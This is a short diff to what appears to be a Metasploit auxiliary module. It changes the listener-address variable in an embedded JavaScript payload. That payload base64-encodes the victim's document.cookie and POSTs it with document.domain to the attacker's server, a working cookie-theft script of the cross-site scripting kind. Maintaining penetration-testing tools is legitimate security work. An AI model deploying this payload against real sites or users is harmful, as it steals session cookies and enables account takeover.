@@ -228,7 +228,7 @@ class MetasploitModule < Msf::Auxiliary
     <script>
     var p = window.btoa(document.cookie);
     var x = new XMLHttpRequest();
-    x.open('POST', "http://#{lookup_lhost}:#{datastore['HTTPPORT']}#{resource_uri}")
+    x.open('POST', "http://#{srvhost_addr}:#{datastore['HTTPPORT']}#{resource_uri}")
     x.setRequestHeader('Content-type', 'text/plain');
     x.send(JSON.stringify({p: p, domain: document.domain}));
     </script>
